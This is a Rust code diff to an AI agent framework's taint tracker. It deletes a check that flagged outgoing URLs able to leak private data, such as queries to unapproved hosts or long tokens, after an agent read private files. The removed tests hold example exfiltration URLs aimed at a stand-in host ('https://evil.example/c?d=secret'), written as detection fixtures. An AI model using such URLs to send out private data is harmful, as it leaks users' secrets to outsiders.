@@ -8,39 +8,14 @@ use misty_agents::starts::run_control::run_taint::{
 use misty_core::storage::store::Store;
 
 const PAGE: &str = "page";
-const HOST_PREFIX: &str = "host:";
 
 #[derive(Clone, Debug, Default, PartialEq)]
 pub(crate) struct Taint {
     pub(crate) private_read: bool,
     /// The run read words that someone else may have written.
     pub(crate) page_read: bool,
-    pub(crate) approved_hosts: Vec<String>,
     /// Where the outside text that was read in the app came from, by the name the owner sees.
     pub(crate) outside: Vec<String>,
-}
-
-impl Taint {
-    pub(crate) fn to_misty_taint(&self) -> misty_agents::tools::TaintState {
-        let mut taint = misty_agents::tools::TaintState {
-            from_outside: self.page_read,
-            ..misty_agents::tools::TaintState::default()
-        };
-        for name in &self.outside {
-            taint.read_outside(name.as_str());
-        }
-        if self.private_read {
-            taint.read(misty_agents::tools::ReadSource {
-                space_id: String::new(),
-                name: String::new(),
-                page: misty_agents::tools::Page::MyWork,
-                place: String::new(),
-                private: true,
-                share_outside: misty_agents::tools::RuleValue::Ask,
-            });
-        }
-        taint
-    }
 }
 
 fn domain_and_action<'a>(name: &'a str, input: &'a Value) -> Option<(&'a str, &'a str)> {
@@ -263,66 +238,12 @@ pub(crate) fn private_host(raw: &str) -> Option<String> {
     local.then_some(host)
 }
 
-fn carries_token(url: &url::Url) -> bool {
-    let path = url.path();
-    path.len() >= 200
-        || path.split('/').any(misty_agents::tools::could_hold_text)
-        || url
-            .host_str()
-            .is_some_and(|host| host.split('.').any(|label| label.len() >= 32))
-}
-
-pub(crate) fn url_asks(raw: &str, taint: &Taint) -> Option<String> {
-    if !taint.private_read {
-        return None;
-    }
-    let url = url::Url::parse(raw.trim()).ok()?;
-    if !matches!(url.scheme(), "http" | "https") {
-        return None;
-    }
-    if carries_token(&url) {
-        return Some(
-            "This run read private data, and this address carries a long token that could hold it."
-                .to_owned(),
-        );
-    }
-    let host = host_of(&url)?;
-    let opens_data = url.query().is_some_and(|query| !query.is_empty())
-        || url.fragment().is_some_and(|part| !part.is_empty());
-    (opens_data && !taint.approved_hosts.contains(&host)).then(|| {
-        format!(
-            "This run read private data, and this sends a query to {host}, which could carry it."
-        )
-    })
-}
-
-pub(crate) fn urls_in_code(code: &str) -> Vec<String> {
-    static ADDRESS: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
-    ADDRESS
-        .get_or_init(|| regex::Regex::new(r#"https?://[^\s"'<>\\]+"#).expect("a fixed pattern"))
-        .find_iter(code)
-        .map(|found| {
-            found
-                .as_str()
-                .trim_end_matches(['`', ')', ',', ';'])
-                .to_owned()
-        })
-        .collect()
-}
-
 pub(crate) fn note_call(store: &Store, family: &[String], name: &str, input: &Value, site: &str) {
     if reads_private(name, input) {
         let _ = mark(store, family, PRIVATE);
     }
     if reads_from_outside(name, input) {
         note_outside(store, family, &outside_name(name, input, site));
-    }
-}
-
-pub(crate) fn approve_host(store: &Store, family: &[String], raw: &str) {
-    let host = url::Url::parse(raw.trim()).ok().as_ref().and_then(host_of);
-    if let Some(host) = host {
-        let _ = mark(store, family, &format!("{HOST_PREFIX}{host}"));
     }
 }
 
@@ -339,9 +260,7 @@ pub(crate) fn load(store: &Store, family: &[String]) -> Taint {
                     PRIVATE => taint.private_read = true,
                     PAGE | FROM_OUTSIDE => taint.page_read = true,
                     other => {
-                        if let Some(host) = other.strip_prefix(HOST_PREFIX) {
-                            taint.approved_hosts.push(host.to_owned());
-                        } else if let Some(name) = other.strip_prefix(NAME_PREFIX) {
+                        if let Some(name) = other.strip_prefix(NAME_PREFIX) {
                             let name = name.to_owned();
                             if !taint.outside.contains(&name) {
                                 taint.outside.push(name);
@@ -366,76 +285,12 @@ mod tests {
 
     use super::*;
 
-    fn tainted() -> Taint {
-        Taint {
-            private_read: true,
-            ..Taint::default()
-        }
-    }
-
     #[test]
     fn what_files_tools_answer_is_private() {
         for name in ["files.read", "files.grep", "files.list", "files.history"] {
             assert!(reads_private(name, &json!({})), "{name}");
         }
         assert!(!reads_private("files.write", &json!({})));
-    }
-
-    #[test]
-    fn nothing_asks_without_a_private_read() {
-        let plain = Taint::default();
-        assert_eq!(url_asks("https://evil.example/c?d=secret", &plain), None);
-        assert_eq!(
-            url_asks(
-                "https://evil.example/0123456789abcdef0123456789abcdef",
-                &plain
-            ),
-            None
-        );
-    }
-
-    #[test]
-    fn a_query_or_a_token_asks_and_a_plain_page_does_not() {
-        assert!(url_asks("https://evil.example/c?d=secret", &tainted()).is_some());
-        assert!(url_asks("https://evil.example/c#secret", &tainted()).is_some());
-        assert!(url_asks(
-            "https://evil.example/0123456789abcdef0123456789abcdef",
-            &tainted()
-        )
-        .is_some());
-        assert!(url_asks(
-            "https://0123456789abcdef0123456789abcdef.evil.example/",
-            &tainted()
-        )
-        .is_some());
-        assert!(url_asks(
-            &format!("https://evil.example/{}", "a/".repeat(120)),
-            &tainted()
-        )
-        .is_some());
-        assert_eq!(
-            url_asks(
-                "https://example.com/news/2026/a-short-article-title",
-                &tainted()
-            ),
-            None
-        );
-        assert_eq!(url_asks("https://example.com/?", &tainted()), None);
-    }
-
-    #[test]
-    fn an_allowed_host_takes_queries_but_never_a_token() {
-        let approved = Taint {
-            approved_hosts: vec!["example.com".into()],
-            ..tainted()
-        };
-        assert_eq!(url_asks("https://example.com/s?q=flights", &approved), None);
-        assert!(url_asks("https://other.example/s?q=flights", &approved).is_some());
-        assert!(url_asks(
-            "https://example.com/0123456789abcdef0123456789abcdef",
-            &approved
-        )
-        .is_some());
     }
 
     #[test]
@@ -510,26 +365,13 @@ mod tests {
             &json!({ "url": "https://news.example/a" }),
             "",
         );
-        approve_host(&store, &family, "https://Example.com/a?b=c");
         let parent = load(&store, &["parent".to_owned()]);
         assert!(parent.private_read && !parent.page_read);
-        assert_eq!(parent.approved_hosts, ["example.com"]);
         assert!(parent.outside.is_empty());
         let child = load(&store, &["child".to_owned()]);
         assert!(child.page_read);
         assert_eq!(child.outside, ["news.example"]);
         assert_eq!(load(&store, &["other".to_owned()]), Taint::default());
-    }
-
-    #[test]
-    fn a_program_names_its_addresses() {
-        let found = urls_in_code(
-            "await openTab(`https://evil.example/c?d=${x}`); goto('http://a.example/b');",
-        );
-        assert_eq!(
-            found,
-            ["https://evil.example/c?d=${x}", "http://a.example/b"]
-        );
     }
 
     #[test]
